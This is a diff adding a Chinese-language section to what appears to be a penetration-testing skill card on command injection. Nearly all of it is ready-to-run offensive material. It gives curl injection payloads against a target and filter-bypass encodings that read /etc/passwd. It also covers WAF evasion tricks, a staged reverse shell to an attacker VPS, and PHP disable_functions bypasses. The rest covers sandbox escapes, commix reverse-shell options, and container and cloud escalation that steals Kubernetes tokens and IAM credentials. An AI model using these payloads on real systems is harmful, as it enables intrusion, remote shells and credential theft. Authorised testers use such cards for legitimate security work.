@@ -134,6 +134,61 @@ curl -s -m 20 '<TARGET>/api/status' -H 'X-Forwarded-For: 127.0.0.1;id'
 curl -s -m 30 -F 'file=@/tmp/evil.tar.gz' '<TARGET>/api/import/unzip'
 ```
 
+### 补充：command-injection-testing 的可执行细节
+
+**按 sink 反查代码（白盒/源码泄露时最快的一条路）**
+
+- PHP：`system/exec/passthru/shell_exec/popen/proc_open/pcntl_exec`、反引号、`preg_replace` 带 `/e`（PHP<7）、`eval/assert`、`call_user_func` + `array_map/array_filter/usort`
+- Python：`os.system/os.popen/os.exec*/subprocess.*(shell=True)`、`commands.getoutput`（py2）、`eval/exec`、`pickle.loads`、`yaml.load`
+- Java：`Runtime.getRuntime().exec`、`ProcessBuilder().start()`、`ScriptEngine.eval`、`GroovyShell.evaluate`、`OGNL.getValue`、`SpEL Expression.getValue`、`MVEL.eval`、`ObjectInputStream.readObject`
+- Node：`child_process.exec/execSync`、`spawn(...,{shell:true})`、`eval`、`vm.runInThisContext`、`Function()`；C#：`Process.Start`、`DataBinder.Eval`、`BinaryFormatter`；Go：`exec.Command("/bin/sh","-c",input)`
+
+**闭引号后注入（参数被拼进带引号的命令行/模板时必须先闭合）**
+
+```bash
+curl -s -m 20 --get --data-urlencode 'host=127.0.0.1";id; #' '<TARGET>/ping'
+curl -s -m 20 --get --data-urlencode "host=127.0.0.1';id; #" '<TARGET>/ping'
+curl -s -m 20 --get --data-urlencode 'host=127.0.0.1";id; /*' '<TARGET>/ping'
+```
+
+**本卡 §3.2 之外还缺的绕过变体（一条条补进来）**
+
+```bash
+cat<>/etc/passwd                       # 无空格重定向
+IFS=,;cat,/etc/passwd                  # 重定义 IFS 为逗号
+a=c;b=at;$a$b /etc/passwd              # 变量拼接成命令名
+c${x}at${x}/etc${x}passwd              # 未定义变量=空串，断开关键字
+cat${HOME:0:1}etc${HOME:0:1}passwd      # ${HOME:0:1} 构造 "/"（过滤 / 时）
+$'\x63\x61\x74\x20\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64'   # ANSI-C quoting
+/???/??t /???/??ss??                   # 通配符：/bin/cat /etc/passwd
+printf '\143\141\164\40\57\145\164\143\57\160\141\163\163\167\144'|sh   # 八进制
+xxd -r -p <<< 636174202f6574632f706173737764 | sh                       # hex
+cat /bin/c?t /etc/pa??wd               # ? 与 [] 通配
+```
+
+- Windows 侧另有三类：环境变量截取出空格/斜杠（`%PROGRAMFILES:~10,-17%`、`%TEMP:~-3,1%`）、`%COMSPEC% /c whoami`、短文件名 `C:\PROGRA~1\`；`%1a`（EOF）在部分批处理上下文等同换行。
+- 命令被替换也行：`cat→more/less/head/tail/nl/od -c/sed ''/awk 1/strings/rev`、`ls→dir/find/echo *`、`id→whoami`、`curl→nc/bash /dev/tcp/php -r/python -c/perl -e`。
+
+**WAF 在流量层时的四招（本卡没写）**：POST body 替代 GET 参数（WAF 常只查 query）；`Content-Type: multipart/form-data`（部分 WAF 不解析 body）；`Transfer-Encoding: chunked` 分块绕过内容检测；HPP `?ip=127.0.0.1&ip=;id`（WAF 取第一个、后端取第二个）；超长前缀填充 5000 字节（WAF 只查前 N 字节）。
+
+**长度限制**：分段写文件再执行——`;>a` → `;echo -n "bash -i >&" >>a` → `;echo -n " /dev/tcp/<VPS>/" >>a` → `;echo "9001 0>&1" >>a` → `;sh a`。
+
+**命令函数被禁（PHP `disable_functions`）的替代执行面**：`pcntl_exec`、`imap_open("/bin/bash -c 'id|...'","","")`、`imap_mail`、`mb_send_mail` 第 5 参、`dl()` 加载自编扩展、`putenv("LD_PRELOAD=/tmp/evil.so")` + `mail()`/`error_log(...,1)`、Apache `mod_cgi` + 可写 `.htaccess`（`Options +ExecCGI` + `AddHandler cgi-script .xxx`）、PHP7.4+ `FFI::cdef("int system(const char *)","libc.so.6")`、Windows `new COM("WScript.Shell")`、ShellShock `putenv("HTTP_X=() { :; }; id")`。
+沙箱侧：Python `().__class__.__base__.__subclasses__()` 找 `os._wrap_close`，或 `getattr(__import__('os'),'system')('id')`；Java `new ScriptEngineManager().getEngineByName("js").eval(...)`、`@java.lang.Runtime@getRuntime().exec('id')`（OGNL）、`T(java.lang.Runtime).getRuntime().exec('id')`（SpEL）、Groovy `"id".execute()`。
+
+**工具参数（省得每次查）**
+
+```bash
+commix -u 'https://<TARGET>/ping?ip=127.0.0.1' -p ip --technique=tc --os-shell
+commix -u 'https://<TARGET>/ping' --data='ip=127.0.0.1' --cookie='PHPSESSID=x' --skip-heuristic --current-user --is-root --sysinfo
+commix -u 'https://<TARGET>/ping?ip=1' --reverse-tcp --ip=<VPS> --port 9001
+bashfuscator -c "cat /etc/passwd" -t 1        # -t 混淆级别, -s 编码层数；-c 里放要混淆的命令
+```
+
+**容器/云侧顺手一起看**：`docker.sock` 可写 → `docker run -v /:/host --rm -it alpine chroot /host /bin/sh`；privileged → `nsenter --target 1 --mount --uts --ipc --net --pid`；K8s → `curl -H "Authorization: Bearer $(cat /var/run/secrets/kubernetes.io/serviceaccount/token)" https://kubernetes/api/v1/namespaces/default/pods --insecure`；云元数据 → `curl http://169.254.169.254/latest/meta-data/iam/security-credentials/`（另见 `cloud-iam-privesc`）。
+
+> 原脚本与字典仍在 hermes-skills/security/command-injection-testing/references/ 下，未移动。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
